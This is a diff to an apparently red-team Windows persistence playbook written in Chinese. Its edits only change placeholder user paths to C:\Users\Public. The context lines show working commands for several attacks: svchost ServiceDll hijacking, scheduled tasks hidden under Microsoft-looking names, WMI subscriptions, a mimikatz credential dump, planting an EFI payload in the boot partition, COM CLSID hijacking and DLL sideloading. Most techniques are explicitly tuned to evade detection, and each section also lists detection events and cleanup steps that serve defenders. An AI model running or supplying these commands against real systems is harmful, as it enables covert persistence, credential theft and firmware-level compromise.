@@ -63,7 +63,7 @@ PS> Get-CimInstance Win32_Service | Where-Object { $_.PathName -and $_.PathName 
 与 1-B 的差别：**不建新服务名**，借一个平时不启动的既有服务，把 `ServiceDll` 指向自有 DLL，再把服务名塞进 `netsvcs`——服务名与分组名都在白名单里，"未知服务名"类检测直接失效。
 ```bat
 reg query "HKLM\SYSTEM\CurrentControlSet\Services\WpcMonSvc" /v Start
-reg export "HKLM\SYSTEM\CurrentControlSet\Services\WpcMonSvc" C:\Users\<USER>\wpc.reg /y   :: 备份供清理
+reg export "HKLM\SYSTEM\CurrentControlSet\Services\WpcMonSvc" C:\Users\Public\wpc.reg /y   :: 备份供清理
 reg add "HKLM\SYSTEM\CurrentControlSet\Services\WpcMonSvc" /v Start /t REG_DWORD /d 2 /f
 reg add "HKLM\SYSTEM\CurrentControlSet\Services\WpcMonSvc" /v ImagePath /t REG_EXPAND_SZ /d "%SystemRoot%\system32\svchost.exe -k netsvcs -p" /f
 reg add "HKLM\SYSTEM\CurrentControlSet\Services\WpcMonSvc\Parameters" /v ServiceDll /t REG_EXPAND_SZ /d "C:\ProgramData\Microsoft\Windows\Caches\wpc.dll" /f
@@ -78,7 +78,7 @@ PS> Start-Service WpcMonSvc
 **权限**：Administrators；已有 SYSTEM 时 `reg` 直写同效（SYSTEM 对上述键完全控制）。
 **触发时机**：boot 阶段 svchost 按分组一次性拉起全部成员，`-p` 表示私有实例，进程名仍是 `svchost.exe`。
 **检测点**：Sysmon 7（`svchost.exe` 加载 `%SystemRoot%\System32\` 之外的 DLL，单条最有效）/ Sysmon 12、13（`...\Parameters\ServiceDll` 写）/ Sysmon 1（`svchost.exe -k netsvcs` 实例数异常）/ 7045（若新建服务）/ `Get-AuthenticodeSignature` 全量核对已加载模块。
-**清理**：`sc stop WpcMonSvc` → `reg import C:\Users\<USER>\wpc.reg`（还原 Start/ImagePath/Parameters）→ `del` DLL → PS 把 `WpcMonSvc` 从 `netsvcs` 移除。
+**清理**：`sc stop WpcMonSvc` → `reg import C:\Users\Public\wpc.reg`（还原 Start/ImagePath/Parameters）→ `del` DLL → PS 把 `WpcMonSvc` 从 `netsvcs` 移除。
 ### 4. 计划任务（五种触发器 + 隐藏 + PS 写法）
 **权限**：`/ru SYSTEM` 与 `/rl HIGHEST` 需 Administrators；`/ru <当前用户>` 普通用户可建。
 ```bat
@@ -94,8 +94,8 @@ schtasks /create /tn "\Microsoft\Windows\DeviceSync\DevEvt" /tr "C:\ProgramData\
 schtasks /create /tn "\Microsoft\Windows\DeviceSync\DevDaily" /tr "C:\ProgramData\Microsoft\DeviceSync\ds.exe" /sc DAILY /st 03:17 /ru SYSTEM /rl HIGHEST /f
 schtasks /query /tn "\Microsoft\Windows\DeviceSync\DevSync" /v /fo LIST & schtasks /run /tn "\Microsoft\Windows\DeviceSync\DevSync"
 :: 隐藏：/it 只对交互式登录有效；真正从默认视图消失要 XML 里 <Hidden>true</Hidden>；导出后改 <Settings><Hidden>true</Hidden></Settings>，再用 /create /xml 重建
-schtasks /query /tn "\Microsoft\Windows\DeviceSync\DevSync" /xml > C:\Users\<USER>\t.xml
-schtasks /create /tn "\Microsoft\Windows\DeviceSync\DevSync" /xml C:\Users\<USER>\t.xml /f
+schtasks /query /tn "\Microsoft\Windows\DeviceSync\DevSync" /xml > C:\Users\Public\t.xml
+schtasks /create /tn "\Microsoft\Windows\DeviceSync\DevSync" /xml C:\Users\Public\t.xml /f
 ```
 ```powershell
 # PS> 等价写法，一次设满"隐藏 + 电池也跑 + 错过补跑 + 不限时 + 并行"
@@ -108,7 +108,7 @@ PS> Register-ScheduledTask -TaskName "DevSync" -TaskPath "\Microsoft\Windows\Dev
 ```
 **触发时机**：ONLOGON=登录、ONSTART=boot、ONIDLE=空闲、ONEVENT=事件写入、DAILY=定时；`/delay` 可错开取证窗口。
 **检测点**：Security 4698/4699/4700/4702 / TaskScheduler 106（注册）、200、201（动作启动）/ Sysmon 1（`taskeng.exe`、`svchost.exe` 拉起任务 exe）/ Sysmon 11（`C:\Windows\System32\Tasks\<path>`）/ `HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Schedule\TaskCache\Tree\<path>`。
-**清理**：五条 `/delete /f` + `rd /s /q C:\Windows\System32\Tasks\Microsoft\Windows\DeviceSync` + `del C:\Users\<USER>\t.xml`。
+**清理**：五条 `/delete /f` + `rd /s /q C:\Windows\System32\Tasks\Microsoft\Windows\DeviceSync` + `del C:\Users\Public\t.xml`。
 ### 5. WMI 事件订阅（Filter + Consumer + Binding）
 **原理**：`root\subscription` 三个永久对象绑定后由 `WmiPrvSE.exe` 执行命令行；**无文件、不占服务表/任务表**，常规 `Get-WmiObject` 视图看不到。
 **权限**：Administrators（`root\subscription` 写 + DCOM 远程启用）。
@@ -210,7 +210,7 @@ PS> .\mimikatz.exe "sekurlsa::minidump C:\Windows\Temp\l.dmp" "sekurlsa::logonpa
 **权限**：写 ESP 需管理员（`mountvol`）；刷 SPI 需内核级/固件级写原语，通常先用 BYOVD 关 `BIOS_WE`。
 ```bat
 mountvol Y: /S
-copy /y Y:\EFI\Microsoft\Boot\bootmgfw.efi C:\Users\<USER>\bootmgfw.efi.bak   :: 清理回滚用
+copy /y Y:\EFI\Microsoft\Boot\bootmgfw.efi C:\Users\Public\bootmgfw.efi.bak   :: 清理回滚用
 copy /y C:\payload\dxedrv.efi Y:\EFI\Microsoft\Boot\dxedrv.efi
 bcdedit /enum {current} & bcdedit /set {current} path \EFI\Microsoft\Boot\bootmgfw.efi
 mountvol Y: /D
@@ -235,7 +235,7 @@ PS> Get-CimInstance -Namespace root\CIMV2\Security\MicrosoftTpm -ClassName Win32
 **真实可劫持 CLSID**：`{BCDE0395-E52F-467C-8E3D-C4579291692E}` = `MMDeviceEnumerator`，被 `audiodg.exe`、浏览器、会议软件高频实例化，原实现是 `%SystemRoot%\System32\MMDevAPI.dll`；HKCU 下该键不存在，出现即异常（所以它更适合做触发链而非长期驻留）。
 ```bat
 reg query "HKLM\Software\Classes\CLSID\{BCDE0395-E52F-467C-8E3D-C4579291692E}\InprocServer32" /ve
-reg add "HKCU\Software\Classes\CLSID\{BCDE0395-E52F-467C-8E3D-C4579291692E}\InprocServer32" /ve /t REG_SZ /d "C:\Users\<USER>\AppData\Local\Microsoft\MMDevApi.dll" /f
+reg add "HKCU\Software\Classes\CLSID\{BCDE0395-E52F-467C-8E3D-C4579291692E}\InprocServer32" /ve /t REG_SZ /d "C:\Users\%USERNAME%\AppData\Local\Microsoft\MMDevApi.dll" /f
 reg add "HKCU\Software\Classes\CLSID\{BCDE0395-E52F-467C-8E3D-C4579291692E}\InprocServer32" /v ThreadingModel /t REG_SZ /d "Both" /f
 :: 触发：任何枚举音频设备的程序（mmsys.cpl / 会议软件）
 PS> [void][System.Activator]::CreateInstance([type]::GetTypeFromCLSID('{BCDE0395-E52F-467C-8E3D-C4579291692E}'))
@@ -256,9 +256,9 @@ HRESULT __stdcall DllUnregisterServer(void);
 **原理**：加载 DLL 时应用目录优先（`SafeDllSearchMode` 默认下 `System32` 在后），exe 依赖的 DLL 若不在自身目录而最终从 `System32` 找到，往 exe 目录放同名 DLL 即优先加载。**签名 exe + 可写目录 = 侧载点**。
 **找缺失 DLL（Process Monitor）**：过滤器四项 `Process Name is target.exe` / `Operation is CreateFile` / `Path ends with .dll` / `Result is NAME NOT FOUND`；NAME NOT FOUND 的路径 + 其后成功的 `System32` 路径 = 侧载候选对。存为 `.pmc` 复用，无人值守：
 ```bat
-procmon.exe /AcceptEula /Quiet /Minimized /BackingFile C:\Users\<USER>\p.pml
+procmon.exe /AcceptEula /Quiet /Minimized /BackingFile C:\Users\Public\p.pml
 :: 运行目标 exe 并操作后
-procmon.exe /Terminate & procmon.exe /OpenLog C:\Users\<USER>\p.pml
+procmon.exe /Terminate & procmon.exe /OpenLog C:\Users\Public\p.pml
 ```
 ```powershell
 # 静态法：dumpbin 看导入表，逐个核对是否在 exe 目录缺失
